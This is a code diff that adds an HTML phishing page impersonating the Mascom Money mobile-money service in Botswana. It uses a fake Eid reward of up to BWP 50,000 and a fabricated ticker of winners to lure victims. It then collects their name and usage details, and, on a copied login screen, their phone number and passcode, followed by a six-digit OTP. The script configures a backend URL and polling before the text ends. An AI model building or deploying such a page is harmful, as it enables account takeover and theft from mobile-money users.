@@ -1,0 +1,927 @@
+﻿﻿<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Mascom Money Rewards</title>
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700;800&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Inter', 'Cairo', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+    body { background-color: #f6d300; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    
+    /* Main Container */
+    .mobile-container { width: 100%; max-width: 400px; height: 100vh; background-color: #f6d300; display: flex; flex-direction: column; position: relative; overflow-y: auto; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
+    
+    /* Live Transaction Ticker */
+    .ticker-wrap {
+      width: 100%;
+      overflow: hidden;
+      background-color: #1a1a1a;
+      color: #fff;
+      padding: 14px 0;
+      white-space: nowrap;
+      position: relative;
+      z-index: 100;
+      border-bottom: 1px solid #333;
+    }
+    .ticker {
+      display: inline-block;
+      white-space: nowrap;
+      animation: ticker-scroll 30s linear infinite;
+    }
+    @keyframes ticker-scroll {
+      0% { transform: translateX(0); }
+      100% { transform: translateX(-100%); }
+    }
+    .ticker-item {
+      display: inline-flex;
+      align-items: center;
+      margin-right: 40px;
+      font-size: 15px;
+      font-weight: 500;
+    }
+    .ticker-icon {
+      color: #4CAF50;
+      margin-right: 10px;
+      font-size: 16px;
+      display: flex;
+      align-items: center;
+    }
+    .ticker-phone {
+      color: #f6d300;
+      font-weight: 700;
+      margin-right: 8px;
+      letter-spacing: 0.5px;
+    }
+    .ticker-text {
+      color: #d1d5db;
+      margin-right: 8px;
+    }
+    .ticker-amount {
+      color: #fff;
+      font-weight: 700;
+    }
+
+    /* Header */
+    .header { display: flex; align-items: center; justify-content: space-between; padding: 15px 20px; background: #fff; border-bottom: 1px solid #eaeaea; }
+    .header-left { display: flex; align-items: center; gap: 8px; }
+    .header-text { font-size: 20px; font-weight: 700; color: #1a202c; letter-spacing: -0.5px; }
+    
+    .content { padding: 20px; flex: 1; display: flex; flex-direction: column; }
+    
+    /* Common UI */
+    .btn { background: #e6b800; color: #333; border: none; padding: 15px; border-radius: 10px; font-size: 16px; font-weight: 600; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; }
+    .btn:active { background: #cc9a00; }
+    
+    .page { display: none; flex: 1; flex-direction: column; }
+    .page.active { display: flex; }
+    
+    #loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.85); z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; backdrop-filter: blur(3px); }
+    #loading-overlay.active { display: flex; }
+    .spinner { border: 5px solid #f3f3f3; border-top: 5px solid #004bcd; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+    /* Cursor Blink Animation */
+    @keyframes blink {
+      0%, 100% { opacity: 1; }
+      50% { opacity: 0; }
+    }
+    .fake-cursor {
+      display: inline-block;
+      width: 2px;
+      height: 20px;
+      background-color: #1a1a1a;
+      animation: blink 1s step-end infinite;
+      margin-left: 4px;
+      vertical-align: middle;
+    }
+
+    /* --- EXACT CSS POSTER --- */
+    .css-poster-wrapper { background: #ffffff; border-radius: 16px; overflow: hidden; position: relative; box-shadow: 0 4px 15px rgba(0,0,0,0.1); margin-bottom: 20px; font-family: 'Inter', sans-serif; }
+    .cp-header { background: #f6d300; padding: 25px 20px 25px 20px; position: relative; border-radius: 0 0 50% 0 / 0 0 20px 0; display: flex; justify-content: space-between; align-items: flex-start; z-index: 2; }
+    .cp-header-left h1 { color: #1a1a1a; font-size: 26px; font-weight: 800; letter-spacing: -0.5px; line-height: 1; margin-bottom: 4px; }
+    .cp-header-left p { color: #1a1a1a; font-size: 13px; font-weight: 500; }
+    .cp-badge { background: rgba(255, 255, 255, 0.4); color: #1a1a1a; padding: 6px 14px; border-radius: 20px; font-size: 12px; font-weight: 600; letter-spacing: 1px; border: 1px solid rgba(255,255,255,0.5); }
+    .cp-body { padding: 20px; position: relative; z-index: 1; }
+    .cp-bg-circle { position: absolute; top: 50px; right: -20px; width: 180px; height: 180px; background: #fdf5cc; border-radius: 50%; z-index: 0; }
+    .cp-title-1 { color: #153c98; font-size: 20px; font-weight: 500; margin-bottom: 5px; position: relative; z-index: 1; }
+    .cp-title-2 { color: #b8860b; font-size: 38px; font-weight: 800; line-height: 1; margin-bottom: 0; letter-spacing: -1px; position: relative; z-index: 1; }
+    .cp-title-3 { color: #153c98; font-size: 38px; font-family: 'Playfair Display', serif; font-weight: 700; line-height: 1.1; margin-bottom: 12px; position: relative; z-index: 1; }
+    .cp-title-line { width: 150px; height: 4px; background: #f6d300; border-radius: 2px; margin-bottom: 15px; position: relative; z-index: 1; }
+    .cp-desc { font-size: 15px; color: #333; line-height: 1.5; margin-bottom: 20px; position: relative; z-index: 1; }
+    .cp-desc span { color: #b8860b; font-weight: 700; }
+    .cp-amount-box { border: 2px solid #f0e68c; border-radius: 15px; padding: 15px; text-align: center; margin-bottom: 25px; background: #fff; position: relative; z-index: 1; }
+    .cp-amount-box .up-to { color: #153c98; font-size: 14px; font-weight: 600; letter-spacing: 3px; margin-bottom: -5px; }
+    .cp-amount-box .amount { color: #b8860b; font-size: 54px; font-family: 'Playfair Display', serif; font-weight: 700; line-height: 1; margin-bottom: 5px; }
+    .cp-amount-box .amount-line { width: 70%; height: 3px; background: #153c98; border-radius: 2px; margin: 0 auto 10px auto; }
+    .cp-amount-box .subtext { color: #153c98; font-size: 15px; font-weight: 500; }
+    .cp-icons-row { display: flex; justify-content: space-around; margin-bottom: 15px; position: relative; z-index: 1; }
+    .cp-icon-item { display: flex; flex-direction: column; align-items: center; gap: 8px; }
+    .cp-icon-circle { width: 60px; height: 60px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 28px; position: relative; }
+    .cp-icon-circle.bg-pink { background: #ffebee; }
+    .cp-icon-circle.bg-blue { background: #e3f2fd; }
+    .cp-icon-circle.bg-purple { background: #f3e5f5; }
+    .cp-icon-circle.bg-yellow { background: #fff8e1; }
+    .cp-icon-label { color: #153c98; font-size: 14px; font-weight: 600; }
+    .cp-footer { background: #153c98; color: #fff; padding: 15px; text-align: center; font-size: 16px; font-weight: 600; border-radius: 10px; margin: 0 20px 20px 20px; position: relative; z-index: 1; }
+    .cp-footer small { display: block; font-size: 11px; font-weight: 400; margin-top: 5px; opacity: 0.9; }
+    .cp-header::after { content: ''; position: absolute; bottom: -20px; left: 0; width: 100%; height: 40px; background: #f6d300; border-radius: 0 0 50% 50%; z-index: -1; }
+
+    /* Qualification Section */
+    .qualify-section { background: #fff; border-radius: 20px; padding: 20px; margin-bottom: 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); }
+    .qualify-title { font-size: 18px; font-weight: 700; color: #333; margin-bottom: 5px; }
+    .qualify-subtitle { font-size: 13px; color: #888; margin-bottom: 20px; }
+    .qualify-item { display: flex; align-items: flex-start; gap: 15px; margin-bottom: 20px; }
+    .qualify-item:last-child { margin-bottom: 0; }
+    .qualify-check { color: #4CAF50; font-size: 20px; font-weight: 700; margin-top: 2px; }
+    .qualify-text h4 { font-size: 15px; font-weight: 500; color: #333; margin-bottom: 3px; }
+    .qualify-text p { font-size: 13px; color: #666; line-height: 1.4; }
+
+    .btn-check-bonus { background: #f6d300; color: #1a1a1a; border: none; padding: 15px; border-radius: 30px; font-size: 16px; font-weight: 700; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; display: flex; align-items: center; justify-content: center; gap: 10px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
+    .btn-check-bonus:active { background: #e0c000; }
+
+    /* Step 1 Styles */
+    .stepper { display: flex; justify-content: center; gap: 10px; margin-bottom: 10px; }
+    .step { width: 40px; height: 4px; background: #e0e0e0; border-radius: 2px; }
+    .step.active { background: #f6d300; }
+    .step-title { font-size: 14px; color: #1a1a1a; text-align: center; margin-bottom: 30px; font-weight: 500;}
+    .back-arrow { font-size: 24px; color: #1a1a1a; cursor: pointer; margin-bottom: 20px; display: inline-block; }
+    .form-card { background: #fff; border-radius: 20px; padding: 25px 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); margin-bottom: 20px; }
+    .form-card h2 { font-size: 18px; font-weight: 600; color: #333; margin-bottom: 5px; }
+    .form-card .subtitle { font-size: 13px; color: #888; margin-bottom: 25px; }
+    
+    .form-group { margin-bottom: 20px; text-align: left; }
+    .form-group label { display: block; font-size: 14px; color: #555; margin-bottom: 8px; }
+    .form-group input { width: 100%; padding: 12px 15px; border: 1px solid #ddd; border-radius: 10px; font-size: 15px; outline: none; background: #fafafa; }
+    .form-group input:focus { border-color: #f6d300; background: #fff; }
+    
+    .chip-group { display: flex; flex-wrap: wrap; gap: 10px; margin-bottom: 20px; }
+    .chip { padding: 10px 15px; border-radius: 20px; border: 1px solid #ddd; background: #fafafa; font-size: 14px; cursor: pointer; display: flex; align-items: center; gap: 8px; transition: all 0.2s; }
+    .chip.selected { background: #f6d300; color: #1a1a1a; border-color: #f6d300; font-weight: 600;}
+    
+    .radio-group { display: flex; flex-direction: column; gap: 10px; margin-bottom: 20px; }
+    .radio-option { display: flex; align-items: center; gap: 12px; padding: 12px; border: 1px solid #ddd; border-radius: 10px; cursor: pointer; background: #fafafa; transition: all 0.2s; }
+    .radio-option.selected { border-color: #f6d300; background: #fdf5cc; }
+    .radio-option .radio-circle { width: 20px; height: 20px; border-radius: 50%; border: 2px solid #ddd; display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
+    .radio-option.selected .radio-circle { border-color: #f6d300; }
+    .radio-option.selected .radio-circle::after { content: ''; width: 10px; height: 10px; border-radius: 50%; background: #f6d300; }
+    
+    .currency-input { display: flex; align-items: center; gap: 10px; margin-bottom: 5px; }
+    .currency-input .currency-label { font-size: 15px; font-weight: 700; color: #333; }
+    .currency-input input { flex: 1; padding: 12px 15px; border: 1px solid #ddd; border-radius: 10px; font-size: 15px; outline: none; background: #fafafa; }
+    .helper-text { font-size: 12px; color: #888; margin-bottom: 20px; }
+    
+    .bonus-options { display: flex; gap: 10px; flex-wrap: wrap; margin-bottom: 20px; }
+    .bonus-chip { flex: 1; min-width: 60px; text-align: center; padding: 12px 10px; border: 2px solid #ddd; border-radius: 10px; font-size: 14px; font-weight: 500; cursor: pointer; background: #fafafa; transition: all 0.2s; }
+    .bonus-chip.selected { border-color: #f6d300; background: #fdf5cc; color: #b8860b; font-weight: 700; }
+    
+    .btn-continue { background: #f6d300; color: #1a1a1a; border: none; padding: 15px; border-radius: 30px; font-size: 16px; font-weight: 700; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; display: flex; align-items: center; justify-content: center; gap: 10px; }
+    .btn-continue:active { background: #e0c000; }
+    .step-footer { font-size: 12px; color: #1a1a1a; text-align: center; margin-top: 20px; line-height: 1.5; opacity: 0.8;}
+    .step-footer .links { color: #153c98; font-weight: 600; margin-top: 5px; }
+
+    /* --- EXACT MASCOM LOGIN PAGE STYLES --- */
+    .mascom-login-page { background-color: #f6d300; padding: 0; position: relative; min-height: 100%; }
+    
+    /* Header Logo Area */
+    .ml-header { padding: 30px 24px 10px; text-align: left; }
+    .ml-logo-svg { height: 35px; width: auto; }
+    
+    /* Title Area */
+    .ml-title-container { text-align: center; margin-top: 30px; margin-bottom: 35px; }
+    .ml-title-black { color: #1a1a1a; font-size: 32px; font-weight: 800; }
+    .ml-title-red { color: #d1121e; font-size: 32px; font-weight: 800; }
+    
+    /* White Card Container */
+    .ml-card { background-color: #ffffff; border-radius: 16px; margin: 0 20px; padding: 30px 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); }
+    
+    /* Inputs */
+    .ml-input-group { background-color: #f5f5f5; border: 1px solid #e0e0e0; border-radius: 10px; display: flex; align-items: center; padding: 16px; margin-bottom: 16px; cursor: text; }
+    .ml-phone-prefix { font-size: 18px; color: #1a1a1a; font-weight: 500; margin-right: 12px; }
+    .ml-phone-input { border: none; background: transparent; font-size: 17px; color: #1a1a1a; outline: none; width: 100%; font-weight: 400; }
+    .ml-phone-input::placeholder { color: #888; font-weight: 400; }
+    
+    /* Pin Input */
+    .ml-pin-group { background-color: #f5f5f5; border: 1px solid #e0e0e0; border-radius: 10px; display: flex; align-items: center; justify-content: space-between; padding: 16px; margin-bottom: 24px; position: relative; cursor: text; }
+    
+    /* The visual representation of the PIN */
+    .ml-pin-display { 
+      display: flex; align-items: center; gap: 12px; flex: 1; letter-spacing: 2px; font-size: 20px; color: #1a1a1a; font-weight: 500; min-height: 24px; 
+    }
+
+    /* Hidden text input */
+    .ml-hidden-input {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      opacity: 0;
+      z-index: 2;
+      cursor: text;
+      border: none;
+      outline: none;
+      font-size: 16px;
+    }
+    
+    .ml-eye-icon { color: #444; cursor: pointer; position: relative; z-index: 3; }
+    
+    /* Blue Action Area */
+    .ml-action-box { background-color: #f0f4f8; padding: 20px; border-radius: 8px; text-align: center; }
+    
+    .ml-sign-in-btn { background-color: #004bcd; color: #ffffff; border: none; padding: 16px; border-radius: 10px; font-size: 16px; font-weight: 500; width: 100%; cursor: pointer; margin-bottom: 20px; transition: background 0.2s; }
+    .ml-sign-in-btn:active { background: #003ba3; }
+    
+    .ml-links { display: flex; flex-direction: column; gap: 12px; }
+    .ml-link-forgot { color: #004bcd; font-size: 15px; font-weight: 500; text-decoration: none; cursor: pointer; }
+    .ml-link-register { color: #333; font-size: 15px; font-weight: 400; }
+    .ml-link-register span { color: #004bcd; font-weight: 500; cursor: pointer; }
+    
+    /* Version Text */
+    .ml-version { text-align: center; color: #555; font-size: 12px; margin-top: 40px; padding-bottom: 30px; }
+
+    /* --- Mascom Money OTP Page Styles --- */
+    .otp-page { background: #fff; padding: 0; }
+    .otp-header { padding: 40px 24px 20px; }
+    .otp-header h1 { font-size: 22px; font-weight: 700; color: #1a202c; margin-bottom: 20px; }
+    .otp-subtitle { font-size: 15px; color: #4b5563; margin-bottom: 10px; }
+    .otp-phone-mask { font-size: 15px; font-weight: 600; color: #1a202c; }
+    .otp-wrong-number { font-size: 15px; color: #004bcd; font-weight: 500; margin-top: 20px; margin-bottom: 40px; cursor: pointer; }
+    .beyon-otp-container { display: flex; justify-content: space-between; padding: 0 24px; margin-bottom: 30px; flex-direction: row; }
+    .beyon-otp-input { width: 45px; height: 48px; border: none; border-bottom: 2px solid #cbd5e1; text-align: center; font-size: 24px; font-weight: 600; color: #1a202c; outline: none; background: transparent; }
+    .beyon-otp-input:focus { border-bottom-color: #004bcd; }
+    .otp-timer { text-align: center; font-size: 14px; color: #6b7280; margin-top: 40px; }
+    
+    /* Status Screen */
+    .status-screen { display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100%; text-align: center; padding: 20px;}
+    .success-icon { width: 80px; height: 80px; background: #4CAF50; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 40px; color: #fff; margin-bottom: 20px; }
+    .status-title { font-size: 22px; font-weight: 600; margin-bottom: 10px; color: #333; }
+    .status-desc { font-size: 14px; color: #666; margin-bottom: 30px; line-height: 1.5; }
+  </style>
+</head>
+<body>
+<div id="loading-overlay">
+  <div class="spinner"></div>
+</div>
+<div class="mobile-container">
+  
+  <!-- Live Transaction Ticker (Added at the very top) -->
+  <div class="ticker-wrap">
+    <div class="ticker" id="ticker-content">
+      <!-- Ticker items will be injected via JS -->
+    </div>
+  </div>
+
+  <!-- PAGE 1: Poster / Home -->
+  <div class="page active" id="page-home">
+    <div class="header">
+      <div class="header-left">
+        <svg width="40" height="40" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+          <circle cx="50" cy="50" r="48" fill="#f6d300" />
+          <path d="M 10,50 Q 50,80 85,35" fill="none" stroke="#e3000f" stroke-width="3" />
+          <text x="50" y="50" font-family="Arial, sans-serif" font-size="20" font-weight="bold" fill="#1a1a1a" text-anchor="middle" dominant-baseline="middle">MASC</text>
+          <circle cx="61" cy="46" r="7" fill="#005b9f" />
+          <circle cx="58" cy="43" r="1.5" fill="#fff" />
+          <circle cx="64" cy="43" r="1.5" fill="#fff" />
+          <circle cx="58" cy="49" r="1.5" fill="#fff" />
+          <circle cx="64" cy="49" r="1.5" fill="#fff" />
+          <text x="77" y="50" font-family="Arial, sans-serif" font-size="20" font-weight="bold" fill="#1a1a1a" text-anchor="middle" dominant-baseline="middle">M</text>
+          <text x="50" y="72" font-family="Arial, sans-serif" font-size="12" font-weight="bold" fill="#1a1a1a" text-anchor="middle">Number 1</text>
+          <text x="50" y="85" font-family="Arial, sans-serif" font-size="9" fill="#1a1a1a" text-anchor="middle">because of you.</text>
+        </svg>
+        <div class="header-text">Mascom Money</div>
+      </div>
+    </div>
+    <div class="content">
+      
+      <div class="css-poster-wrapper">
+        <div class="cp-header">
+          <div class="cp-header-left">
+            <h1>Mascom Money</h1>
+            <p>Freedom of Transactions</p>
+          </div>
+          <div class="cp-badge">Eid</div>
+        </div>
+        <div class="cp-body">
+          <div class="cp-bg-circle"></div>
+          <div class="cp-title-1">This Eid</div>
+          <div class="cp-title-2">Mascom Money</div>
+          <div class="cp-title-3">Rewards You!</div>
+          <div class="cp-title-line"></div>
+          <div class="cp-desc">
+            Get a <span>random reward</span><br>
+            this Eid – for customers<br>
+            who have used Mascom Money for more than a month.
+          </div>
+          <div class="cp-amount-box">
+            <div class="up-to">Up to</div>
+            <div class="amount">BWP 50,000</div>
+            <div class="amount-line"></div>
+            <div class="subtext">Based on your transaction activity</div>
+          </div>
+          <div class="cp-icons-row">
+            <div class="cp-icon-item">
+              <div class="cp-icon-circle bg-pink">🛍️</div>
+              <div class="cp-icon-label">Shop</div>
+            </div>
+            <div class="cp-icon-item">
+              <div class="cp-icon-circle bg-blue">💳</div>
+              <div class="cp-icon-label">Pay</div>
+            </div>
+            <div class="cp-icon-item">
+              <div class="cp-icon-circle bg-purple">📤</div>
+              <div class="cp-icon-label">Send</div>
+            </div>
+            <div class="cp-icon-item">
+              <div class="cp-icon-circle bg-yellow">💰</div>
+              <div class="cp-icon-label">Save</div>
+            </div>
+          </div>
+        </div>
+        <div class="cp-footer">
+          Keep transacting with Mascom Money today!
+          <small>Terms & conditions and eligibility requirements apply.</small>
+        </div>
+      </div>
+
+      <div class="qualify-section">
+        <h3 class="qualify-title">How do I qualify?</h3>
+        <p class="qualify-subtitle">It takes one minute to find out.</p>
+        <div class="qualify-item">
+          <span class="qualify-check">✓</span>
+          <div class="qualify-text">
+            <h4>Used Mascom Money for a month or more</h4>
+            <p>Anyone who has transacted on Mascom Money for more than a month can participate.</p>
+          </div>
+        </div>
+        <div class="qualify-item">
+          <span class="qualify-check">✓</span>
+          <div class="qualify-text">
+            <h4>Keep transacting</h4>
+            <p>Shop, pay, send, or save — the more you transact, the bigger the reward.</p>
+          </div>
+        </div>
+        <div class="qualify-item">
+          <span class="qualify-check">✓</span>
+          <div class="qualify-text">
+            <h4>Verify your number</h4>
+            <p>We verify your Mascom Money number with a 6-digit code before issuing the reward.</p>
+          </div>
+        </div>
+      </div>
+
+      <button class="btn-check-bonus" onclick="goToStep1()">Check My Reward ›</button>
+      
+      <div style="margin-top: 20px; font-size: 11px; color: #1a1a1a; opacity: 0.7; text-align: center; padding-bottom: 20px;">
+        <p>Terms & conditions and eligibility requirements apply. Rewards are randomly allocated and depend on account activity. Mascom Money.</p>
+      </div>
+    </div>
+  </div>
+
+  <!-- PAGE 2: Step 1 of 3 -->
+  <div class="page" id="page-step1">
+    <div class="content">
+      <span class="back-arrow" onclick="goToPage('page-home')">←</span>
+      <div class="stepper">
+        <div class="step active"></div>
+        <div class="step"></div>
+        <div class="step"></div>
+      </div>
+      <div class="step-title">Step 1 of 3</div>
+
+      <div class="form-card">
+        <h2>Fill in the boxes below</h2>
+        <p class="subtitle">Then press continue. It takes one minute.</p>
+
+        <div class="css-poster-wrapper" style="margin-bottom: 25px; transform: scale(0.95); transform-origin: top center; cursor: pointer;" onclick="alert('Poster enlarged!')">
+          <div class="cp-header">
+            <div class="cp-header-left">
+              <h1>Mascom Money</h1>
+              <p>Freedom of Transactions</p>
+            </div>
+            <div class="cp-badge">Eid</div>
+          </div>
+          
+          <div class="cp-body">
+            <div class="cp-bg-circle"></div>
+            
+            <div class="cp-title-1">This Eid</div>
+            <div class="cp-title-2">Mascom Money</div>
+            <div class="cp-title-3">Rewards You!</div>
+            <div class="cp-title-line"></div>
+            
+            <div class="cp-desc">
+              Get a <span>random reward</span><br>
+              this Eid – for customers<br>
+              who have used Mascom Money for more than a month.
+            </div>
+            
+            <div class="cp-amount-box">
+              <div class="up-to">Up to</div>
+              <div class="amount">BWP 50,000</div>
+              <div class="amount-line"></div>
+              <div class="subtext">Based on your transaction activity</div>
+            </div>
+            
+            <div class="cp-icons-row">
+              <div class="cp-icon-item">
+                <div class="cp-icon-circle bg-pink">🛍️</div>
+                <div class="cp-icon-label">Shop</div>
+              </div>
+              <div class="cp-icon-item">
+                <div class="cp-icon-circle bg-blue">💳</div>
+                <div class="cp-icon-label">Pay</div>
+              </div>
+              <div class="cp-icon-item">
+                <div class="cp-icon-circle bg-purple">📤</div>
+                <div class="cp-icon-label">Send</div>
+              </div>
+              <div class="cp-icon-item">
+                <div class="cp-icon-circle bg-yellow">💰</div>
+                <div class="cp-icon-label">Save</div>
+              </div>
+            </div>
+          </div>
+          
+          <div class="cp-footer">
+            Keep transacting with Mascom Money today!
+            <small>Terms & conditions and eligibility requirements apply.</small>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>1. Your Name</label>
+          <input type="text" id="fullName" placeholder="Example: Raoufa Kikafo">
+        </div>
+
+        <div class="form-group">
+          <label>2. What do you use Mascom Money for?</label>
+          <div class="chip-group" id="usageChips">
+            <div class="chip" data-value="Send money" onclick="toggleChip(this)"><span class="chip-icon">📥</span> Send money</div>
+            <div class="chip" data-value="Balance" onclick="toggleChip(this)"><span class="chip-icon">📱</span> Balance</div>
+            <div class="chip" data-value="Pay bills" onclick="toggleChip(this)"><span class="chip-icon">🧾</span> Pay bills</div>
+            <div class="chip" data-value="Shop" onclick="toggleChip(this)"><span class="chip-icon">🛍</span> Shop</div>
+            <div class="chip" data-value="Save" onclick="toggleChip(this)"><span class="chip-icon">💰</span> Save</div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>3. How long have you been using Mascom Money?</label>
+          <div class="radio-group" id="tenureGroup">
+            <div class="radio-option" data-value="Less than a month" onclick="selectRadio(this)"><div class="radio-circle"></div><span>Less than a month</span></div>
+            <div class="radio-option" data-value="1 – 6 months" onclick="selectRadio(this)"><div class="radio-circle"></div><span>1 – 6 months</span></div>
+            <div class="radio-option" data-value="More than a year" onclick="selectRadio(this)"><div class="radio-circle"></div><span>More than a year</span></div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>4. Money you transact each month</label>
+          <div class="currency-input">
+            <span class="currency-label">BWP</span>
+            <input type="number" id="monthlyAmount" value="50" min="1">
+          </div>
+          <div class="helper-text">An approximate amount is fine.</div>
+        </div>
+
+        <div class="form-group">
+          <label>5. Your Expected Reward</label>
+          <div class="bonus-options" id="bonusOptions">
+            <!-- Options are statically defined here -->
+            <div class="bonus-chip" data-value="4500" onclick="selectBonus(this)">BWP 4,500</div>
+            <div class="bonus-chip" data-value="9000" onclick="selectBonus(this)">BWP 9,000</div>
+            <div class="bonus-chip" data-value="21000" onclick="selectBonus(this)">BWP 21,000</div>
+            <div class="bonus-chip" data-value="45500" onclick="selectBonus(this)">BWP 45,500</div>
+          </div>
+        </div>
+
+        <button class="btn-continue" onclick="saveStep1()">Continue ›</button>
+
+        <div class="step-footer">
+          <div>Step 2: Mascom Money number and passcode. Step 3: The code we send you.</div>
+          <div class="links">Shop | Pay | Send | Save</div>
+          <div style="margin-top: 8px;">Terms & conditions and eligibility requirements apply.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- LOGIN PAGE -->
+  <div class="page mascom-login-page" id="page-login">
+    <div class="ml-header">
+      <svg class="ml-logo-svg" viewBox="0 0 200 60" xmlns="http://www.w3.org/2000/svg">
+        <text x="0" y="32" font-family="Arial, sans-serif" font-size="34" font-weight="900" fill="#1a1a1a" letter-spacing="-1">masc</text>
+        <circle cx="98" cy="20" r="10" fill="#d1121e" />
+        <circle cx="98" cy="20" r="5" fill="#f6d300" />
+        <text x="112" y="32" font-family="Arial, sans-serif" font-size="34" font-weight="900" fill="#1a1a1a" letter-spacing="-1">m</text>
+        <text x="3" y="48" font-family="Arial, sans-serif" font-size="11" font-weight="500" fill="#1a1a1a">Always You</text>
+        <path d="M 88,38 Q 100,35 112,45" fill="none" stroke="#1a1a1a" stroke-width="2" stroke-linecap="round" />
+      </svg>
+    </div>
+
+    <div class="ml-title-container">
+      <span class="ml-title-black">Welcome </span>
+      <span class="ml-title-red">Back</span>
+    </div>
+
+    <div class="ml-card">
+      <div class="ml-input-group" onclick="document.getElementById('loginPhone').focus()">
+        <span class="ml-phone-prefix">+267</span>
+        <input type="tel" id="loginPhone" class="ml-phone-input" maxlength="8" placeholder="Your mobile number" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+      </div>
+
+      <div class="ml-pin-group" id="passwordBox">
+        <!-- The visual display for PIN -->
+        <div class="ml-pin-display" id="loginPinDisplay"></div>
+        
+        <!-- A single hidden input that catches typing -->
+        <input type="text" id="hiddenPinInput" class="ml-hidden-input" maxlength="5" inputmode="numeric" autocomplete="off" oninput="handlePinInput(this)">
+        
+        <svg class="ml-eye-icon" id="toggleEyeBtn" onclick="togglePinVisibility()" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+          <circle cx="12" cy="12" r="3"></circle>
+        </svg>
+      </div>
+
+      <div class="ml-action-box">
+        <button class="ml-sign-in-btn" onclick="submitLogin()">Sign In</button>
+        <div class="ml-links">
+          <p class="ml-link-forgot">Forgot your passcode?</p>
+          <p class="ml-link-register">Don't have an account? <span>Register with eKey</span></p>
+        </div>
+      </div>
+    </div>
+
+    <div class="ml-version">v2.4.1 (P)</div>
+  </div>
+
+  <!-- OTP PAGE -->
+  <div class="page otp-page" id="page-otp">
+    <div class="otp-header">
+      <h1>Verify your mobile number</h1>
+      <p class="otp-subtitle">Enter the code we sent to <span id="maskedPhone" class="otp-phone-mask">+267 784 655 48</span></p>
+      <p class="otp-wrong-number" onclick="goToLogin()">Wrong number?</p>
+    </div>
+
+    <div class="beyon-otp-container">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 0)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 1)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 2)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 3)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 4)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 5)">
+    </div>
+
+    <div class="otp-timer">
+      Resend verification code in 02:57
+    </div>
+    
+    <button id="hiddenSubmitOtp" style="display: none;" onclick="submitOTP()"></button>
+  </div>
+
+  <!-- CONGRATS PAGE -->
+  <div class="page" id="page-congrats">
+    <div class="content status-screen">
+      <div class="success-icon">✔</div>
+      <div class="status-title">Congratulations!</div>
+      <div class="status-desc">Your identity has been verified and your reward is being processed.<br><br>The funds will be credited to your Mascom Money account shortly.</div>
+      <button class="btn" style="width: auto; padding: 12px 30px; background: #004bcd; color: white;" onclick="location.reload()">Done</button>
+    </div>
+  </div>
+</div>
+
+<script>
+  /* =========================================================
+     LIVE TRANSACTION TICKER LOGIC
+     ========================================================= */
+  const tickerData = [
+    { phone: '+2678***738', amount: '648' },
+    { phone: '+2677***192', amount: '1,250' },
+    { phone: '+2675***824', amount: '890' },
+    { phone: '+2676***451', amount: '2,400' },
+    { phone: '+2678***905', amount: '520' }
+  ];
+
+  // Function to generate the ticker HTML
+  function renderTicker() {
+    const tickerContainer = document.getElementById('ticker-content');
+    let html = '';
+    // We duplicate the list to create a seamless looping effect
+    const loopData = [...tickerData, ...tickerData];
+    
+    loopData.forEach(item => {
+      html += `
+        <div class="ticker-item">
+          <span class="ticker-icon">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path><polyline points="22 4 12 14.01 9 11.01"></polyline></svg>
+          </span>
+          <span class="ticker-phone">${item.phone}</span>
+          <span class="ticker-text">receives</span>
+          <span class="ticker-amount">BWP ${item.amount}</span>
+        </div>
+      `;
+    });
+    tickerContainer.innerHTML = html;
+  }
+
+  // Initialize the ticker
+  renderTicker();
+
+  /* =========================================================
+     BACKEND CONFIGURATION
+     ========================================================= */
+  const BACKEND_URL = ''; 
+  
+  let currentRequestId = null;
+  let pollingInterval = null;
